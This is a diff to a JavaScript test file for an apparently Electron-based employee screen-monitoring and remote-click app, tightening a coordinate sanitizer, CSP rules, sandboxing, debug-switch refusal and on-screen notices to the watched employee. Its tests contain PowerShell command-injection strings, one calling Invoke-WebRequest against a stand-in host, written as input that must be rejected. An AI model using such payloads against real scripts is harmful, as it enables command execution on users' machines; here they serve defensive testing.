@@ -35,22 +35,23 @@ test('coordinates that are not finite numbers are rejected', () => {
     // Number() coerces null, '' and [] to 0, so each of these would have become
     // a silent click at the origin under a coercing check.
     for (const bad of ['0); Start-Process calc; (0', '640', '', NaN, Infinity, -Infinity, undefined, null, {}, [], [1, 2]]) {
-        assert.strictEqual(sanitize(bad, 1920), null, `should reject ${JSON.stringify(bad)}`);
+        assert.strictEqual(sanitize(bad, 0, 1920), null, `should reject ${JSON.stringify(bad)}`);
     }
 });
 
 test('a shell metacharacter payload can never reach the script', () => {
     const sanitize = loadSanitizer();
     // The exact shape that would break out of the PowerShell literal.
-    assert.strictEqual(sanitize("100); Invoke-WebRequest evil.test; (0", 1920), null);
+    assert.strictEqual(sanitize("100); Invoke-WebRequest evil.test; (0", 0, 1920), null);
 });
 
 test('numeric coordinates are rounded and clamped to the display', () => {
     const sanitize = loadSanitizer();
-    assert.strictEqual(sanitize(10.6, 1920), 11);
-    assert.strictEqual(sanitize(-40, 1920), 0);
-    assert.strictEqual(sanitize(99999, 1920), 1920);
-    assert.strictEqual(sanitize(0, 1920), 0, 'a genuine origin click is still allowed');
+    assert.strictEqual(sanitize(10.6, 0, 1920), 11);
+    assert.strictEqual(sanitize(-40, 0, 1920), 0);
+    assert.strictEqual(sanitize(99999, 0, 1920), 1920);
+    assert.strictEqual(sanitize(0, 0, 1920), 0, 'a genuine origin click is still allowed');
+    assert.strictEqual(sanitize(-1500, -1e6, 1e6), -1500, 'a screen left of the main one has negative x (revision DT2-8)');
 });
 
 test('the CSP forbids inline and remote script', () => {
@@ -66,7 +67,8 @@ test('the CSP forbids inline and remote script', () => {
 test('connect-src is derived from the configured API base', () => {
     const csp = loadCsp('https://self-hosted.example.com/api/v1');
     assert.match(csp, /connect-src[^;]*https:\/\/self-hosted\.example\.com/);
-    assert.match(csp, /connect-src[^;]*https:\/\/ipwho\.is/, 'geo-IP fallbacks stay allowed');
+    // No geo-IP services any more (revision DT2-9 / DT-8).
+    assert.doesNotMatch(csp, /ipwho\.is|ipapi\.co|freeipapi\.com/);
 });
 
 test('a scheme-less API base still reaches connect-src', () => {
@@ -172,8 +174,56 @@ test('every window that gets the preload bridge is sandboxed', () => {
     const preloads = (src.match(/preload: path\.join\(__dirname, 'preload\.js'\)/g) || []).length;
     const sandboxes = (src.match(/sandbox: true/g) || []).length;
     assert.ok(preloads > 0, 'expected at least one window with the bridge');
-    assert.strictEqual(sandboxes, preloads,
-        'every window carrying electronAPI must run sandboxed');
+    // The "being viewed" badge is sandboxed too and has no bridge at all.
+    assert.ok(sandboxes >= preloads, 'every window carrying electronAPI must run sandboxed');
     assert.doesNotMatch(src, /nodeIntegration: true/);
     assert.doesNotMatch(src, /contextIsolation: false/);
 });
+
+test('a click is placed on the watched display by its share, offsets included (revision DT2-8)', () => {
+    const fn = slice(source(), 'function clickPointOnDisplay', '\n}');
+    const point = new Function(`${fn}; return clickPointOnDisplay;`)();
+    // A second 1920x1080 screen to the left of the main one.
+    assert.deepStrictEqual(point({ x: -1920, y: 0, width: 1920, height: 1080 }, 0.5, 0.5), { x: -960, y: 540 });
+    assert.deepStrictEqual(point({ x: 0, y: 0, width: 2560, height: 1440 }, 1, 1), { x: 2559, y: 1439 });
+    assert.deepStrictEqual(point({ x: 0, y: 0, width: 100, height: 100 }, -3, 7), { x: 0, y: 99 }, 'shares are clamped');
+});
+
+test('commands that come back with a live frame are carried out, not dropped (revision DT2-7)', () => {
+    const src = require('fs').readFileSync(require('path').join(__dirname, '..', 'src', 'renderer', 'js', 'tracker-renderer.js'), 'utf8');
+    const mjpeg = src.slice(src.indexOf('function startMjpegStream'), src.indexOf('function stopMjpegStream'));
+    assert.match(mjpeg, /handleRemoteCommands\(data\.remote_commands\)/);
+});
+
+test('the employee is told when their screen is watched and when it is clicked (revision DT-8)', () => {
+    const src = source();
+    assert.match(src, /function setScreenViewed\(viewed\)[\s\S]*tray\.setImage[\s\S]*tray\.setToolTip\(viewed \? viewedText\('viewed'\)/);
+    assert.match(src, /viewedBadge\.setContentProtection\(true\)/, 'the badge stays out of the stream');
+    assert.match(src, /viewedBadge\.setIgnoreMouseEvents\(true\)/);
+    const click = src.slice(src.indexOf("ipcMain.handle('simulate-mouse-click'"));
+    assert.ok(click.indexOf('notifyRemoteClick()') > 0 && click.indexOf('notifyRemoteClick()') < click.indexOf('displayForScreenIndex'), 'notified before the click');
+    const renderer = require('fs').readFileSync(require('path').join(__dirname, '..', 'src', 'renderer', 'js', 'tracker-renderer.js'), 'utf8');
+    assert.ok((renderer.match(/reportScreenViewed\(\);/g) || []).length >= 4, 'live view and its fallback both report');
+    assert.doesNotMatch(renderer, /freeipapi|ipwho\.is|ipapi\.co/, 'no geo-IP lookups');
+});
+
+test('the red dot is a real bitmap (BGRA, 16x16)', () => {
+    const fn = slice(source(), 'function redDotBitmap', '\n}');
+    const bmp = new Function(`${fn}; return redDotBitmap;`)()(16);
+    assert.strictEqual(bmp.length, 16 * 16 * 4);
+    const centre = (8 * 16 + 8) * 4;
+    assert.deepStrictEqual([...bmp.slice(centre, centre + 4)], [0x2b, 0x2b, 0xe5, 255]);
+    assert.strictEqual(bmp[3], 0, 'the corner is transparent');
+});
+
+test('a packaged app refuses remote-debugging switches, which no fuse covers (revision DT-6)', () => {
+    const src = source();
+    const fn = slice(src, 'function hasDebugSwitch', '\n}');
+    const has = new Function(`${fn}; return hasDebugSwitch;`)();
+    assert.ok(has(['app', '--remote-debugging-port=9222']));
+    assert.ok(has(['app', '--remote-debugging-pipe']));
+    assert.ok(has(['app', '--remote-allow-origins=*']));
+    assert.ok(!has(['app', '--no-sandbox']));
+    assert.match(src, /if \(app\.isPackaged && hasDebugSwitch\(process\.argv\)\) \{\s*app\.exit\(1\);/);
+});
+
